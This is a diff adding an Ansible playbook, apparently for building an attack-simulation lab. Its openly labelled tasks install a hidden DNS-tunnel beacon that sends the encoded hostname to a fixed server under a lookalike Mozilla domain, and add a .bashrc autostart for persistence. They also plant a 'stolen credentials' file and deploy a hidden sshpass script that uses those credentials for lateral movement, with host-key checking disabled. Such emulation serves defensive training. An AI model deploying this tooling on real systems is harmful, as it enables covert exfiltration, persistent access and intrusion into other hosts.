@@ -1,0 +1,62 @@
+---
+- name: Install dnsutils and ssh client
+  apt:
+    name:
+      - dnsutils
+      - openssh-client
+      - sshpass
+    state: present
+  when: ansible_os_family == 'Debian'
+
+- name: Deploy the DNS-tunnel beacon script
+  copy:
+    dest: /usr/local/bin/.dns-sync
+    mode: "0755"
+    content: |
+      #!/bin/bash
+      echo $$ > /var/run/dns-sync.pid
+      while true; do
+        DATA=$(hostname | base64 | tr -d '=')
+        dig @192.168.40.5 "${DATA}.mozilla-plugins.com" +short >/dev/null 2>&1
+        sleep 60
+      done
+
+- name: Append beacon autostart to user's .bashrc (persistence)
+  blockinfile:
+    path: /home/cyrano/.bashrc
+    create: yes
+    owner: cyrano
+    group: cyrano
+    marker: "# dns-sync autostart {mark}"
+    block: |
+      if [ ! -f /var/run/dns-sync.pid ]; then
+        nohup /usr/local/bin/.dns-sync >/dev/null 2>&1 &
+      fi
+
+- name: Ensure creds cache directory exists
+  file:
+    path: /home/cyrano/.cache
+    state: directory
+    owner: cyrano
+    group: cyrano
+    mode: "0700"
+
+- name: Plant stolen credentials file
+  copy:
+    dest: /home/cyrano/.cache/.peer_creds
+    owner: cyrano
+    group: cyrano
+    mode: "0600"
+    content: |
+      host=192.168.50.6
+      user=cyrano
+      password=cyrano
+
+- name: Deploy stolen-credentials lateral movement script
+  copy:
+    dest: /usr/local/bin/.peer-sync
+    mode: "0755"
+    content: |
+      #!/bin/bash
+      . /home/cyrano/.cache/.peer_creds
+      sshpass -p "$password" ssh -o StrictHostKeyChecking=no "$user@$host" 'id' >> /var/log/peer-sync.log 2>&1
